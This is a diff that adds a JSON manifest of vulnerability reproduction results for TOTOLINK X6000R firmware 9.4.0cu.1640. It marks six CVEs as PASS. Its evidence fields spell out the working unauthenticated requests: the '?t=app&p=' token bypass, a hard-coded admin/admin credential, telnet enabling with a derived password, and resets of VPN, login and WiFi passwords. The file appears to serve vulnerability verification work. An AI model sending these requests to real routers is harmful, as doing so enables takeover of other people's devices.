@@ -1,0 +1,89 @@
+{
+  "schema": 1,
+  "software": "TOTOLINK X6000R",
+  "version": "9.4.0cu.1640_B20260528",
+  "image": {
+    "tag": "totolink-x6000r:9.4.0cu.1640_B20260528",
+    "digest": "sha256:7e7ef580678e2cf505e869c8921417f74d3ee218ad5fbf4ed8e41c2c1fec780c"
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-155294",
+      "title": "TOTOLINK X6000R 9.4.0cu.1640_B20260528 shttpd 鉴权绕过（t=app 分支跳过 token 校验，未授权读取 LAN 配置）",
+      "verdict": "PASS",
+      "evidence": "POST /cgi-bin/cstecgi.cgi?t=app&p= topicurl=getLanCfg returned 200 lanIp=192.168.1.1 without any token; controls no-query / t=app&p=wrong / t=other&p= / p= all returned errcode -1 token invalid",
+      "poc": "poc/cve-2026-155294.py",
+      "report": "REPORT-CVE-2026-155294.md",
+      "verified_at": "2026-12-18T12:50:46Z",
+      "nonce": "RV-c549fdd0b14ef59770202401",
+      "pcap": "evidence/CVE-2026-155294.pcap",
+      "pcap_sha256": "c7ca8e5424f88cc978ceff5b98933f8d38e140e322a2ff47359e0caf5f434832",
+      "pcap_packets": 84
+    },
+    {
+      "id": "CVE-2026-155293",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /cgi-bin/cstecgi.cgi {\"topicurl\":\"getSysStatusCfg\"} returned 200 model=X6000R fmVersion=V9.4.0cu.1640 lanMac=1C:F4:08:53:15:6C with no token; control getLanCfg without token still returned errcode -1 token invalid",
+      "title": "CVE-2026-155293 —— TOTOLINK X6000R 9.4.0cu.1640_B20260528 getSysStatusCfg 缺少鉴权（未授权读取设备系统状态）（复现报告）",
+      "verified_at": "2026-12-18T13:24:05Z",
+      "nonce": "RV-8ea27fb3a1f2028c00f29baf",
+      "poc": "poc/cve-2026-155293.py",
+      "report": "REPORT-CVE-2026-155293.md",
+      "pcap": "evidence/CVE-2026-155293.pcap",
+      "pcap_sha256": "6fb9005a9bb644bec869c0fe48cf3a5c3394dd6ccb225a114dda612ed8ad8e69",
+      "pcap_packets": 42
+    },
+    {
+      "id": "CVE-2026-155295",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /cgi-bin/cstecgi.cgi with topicurl getVpnAccountCfg/setVpnAccountCfg/delVpnAccountCfg all succeeded with no token: get returned the rule list, set created account bdvpnacct (re-read showed plaintext pass), del removed it; controls getLanCfg and setVpnPassCfg without token returned errcode -1 token invalid",
+      "title": "CVE-2026-155295 —— TOTOLINK X6000R 9.4.0cu.1640_B20260528 VPN 账号三个 topic 缺少鉴权（未授权读取/写入/删除 `/etc/config/ppp_user` 里的明文口令）",
+      "verified_at": "2026-12-18T13:34:00Z",
+      "nonce": "RV-8a4432ab9ab674177096b625",
+      "poc": "poc/cve-2026-155295.py",
+      "report": "REPORT-CVE-2026-155295.md",
+      "pcap": "evidence/CVE-2026-155295.pcap",
+      "pcap_sha256": "fd76f0e103da5212978b4b26060ad98f7eaab0f6e81fcb4feebc05d7bc53c36e",
+      "pcap_packets": 98
+    },
+    {
+      "id": "CVE-2026-155296",
+      "verdict": "PASS",
+      "evidence": "hard-coded factory admin credential (admin/admin, md5 21232f297a57a5a743894a0e4a801fc3, /etc/config/system) is accepted twice on 1640 without any token: (1) unauthenticated setAppBind with bind_password=md5(\"admin\") returns error=success and writes crpc.app_bind, after which ?t=app&p=<app_bind> getLanCfg returns lanIp=192.168.1.1; (2) loginAuth with md5(admin)/md5(admin) returns loginFlag 0 \"Login Succeeded\" + token; controls: wrong bind_password -> error=fail, ?t=app&p=wrongvalue -> token invalid, wrong login password -> Login Failed",
+      "title": "CVE-2026-155296 —— TOTOLINK X6000R 9.4.0cu.1640_B20260528 shttpd cstecgi.cgi 硬编码凭据（出厂 admin/admin 与 `?t=app` 的 app 通道凭据）",
+      "verified_at": "2026-12-18T13:43:54Z",
+      "nonce": "RV-952e0ef72fccf45869c3b757",
+      "poc": "poc/cve-2026-155296.py",
+      "report": "REPORT-CVE-2026-155296.md",
+      "pcap": "evidence/CVE-2026-155296.pcap",
+      "pcap_sha256": "6fe11e3780eee08dfb01fde177f0be96f78d19fc5c5a01b81c0f31d56f88b99b",
+      "pcap_packets": 140
+    },
+    {
+      "id": "CVE-2026-140263",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /cgi-bin/cstecgi.cgi?action=telnet went to sub_4151C0 without any token: enable=2 and enable=1 with password=MzJmMjYzZjJjOA (base64 of sysinfo.commitid 32f263f2c8) and code=12182026 (device date, from the HTTP Date header) both returned errcode 0 OK; controls: wrong password -3, wrong code -4, action=telnetX -1, enable=3 -2, non-numeric enable -9 Parameter Error, getLanCfg without token -> token invalid",
+      "title": "CVE-2026-140263 —— TOTOLINK X6000R 9.4.0cu.1640_B20260528 `action=telnet` 分支缺鉴权 + 由 commitid 派生的固定口令（未认证改 root 口令并起 telnetd）",
+      "verified_at": "2026-12-18T13:49:22Z",
+      "nonce": "RV-d9afa9624e008c686b6b2bbf",
+      "poc": "poc/cve-2026-140263.py",
+      "report": "REPORT-CVE-2026-140263.md",
+      "pcap": "evidence/CVE-2026-140263.pcap",
+      "pcap_sha256": "cfebb551523b05c806d0c6d2973b7cc4f372dc230553557c9b445699620be1b6",
+      "pcap_packets": 122
+    },
+    {
+      "id": "CVE-2023-46978",
+      "verdict": "PASS",
+      "evidence": "?t=app&p= bypass setWizardCfg returned success on 1640, getSysStatusCfg readback showed key ''->'bBwifi2026' / key5g ''->'bBwifi5g2026', and loginAuth with md5(new password) returned Login Succeeded; the same request without the bypass is token invalid",
+      "title": "CVE-2023-46978 —— TOTOLINK X6000R 9.4.0cu.1640_B20260528 setWizardCfg 可重置登录密码与 WiFi 密码（经 t=app 鉴权绕过）",
+      "verified_at": "2026-12-18T13:58:19Z",
+      "nonce": "RV-45632802d93ae6071cad3284",
+      "poc": "poc/cve-2023-46978.py",
+      "report": "REPORT-CVE-2023-46978.md",
+      "pcap": "evidence/CVE-2023-46978.pcap",
+      "pcap_sha256": "c2be6110f31950ba16489d937a166e67534eacfd0da5963108ed93afb323d740",
+      "pcap_packets": 70
+    }
+  ]
+}
